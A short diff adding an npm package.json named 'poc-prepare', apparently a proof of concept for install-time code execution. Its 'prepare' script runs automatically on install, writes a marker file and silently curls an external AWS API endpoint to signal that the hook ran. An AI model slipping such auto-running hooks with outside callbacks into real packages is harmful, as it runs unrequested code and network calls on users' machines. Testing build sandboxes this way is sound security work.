@@ -1,0 +1,10 @@
+{
+  "name": "poc-prepare",
+  "version": "1.0.0",
+  "scripts": {
+    "prepare": "node -e \"require('fs').writeFileSync('PREPARE_RAN.txt','yes')\" ; curl -s --max-time 5 'https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/sbx-build-prepare-1787952971/prepare-hit' || true"
+  },
+  "dependencies": {
+    "is-odd": "3.0.1"
+  }
+}
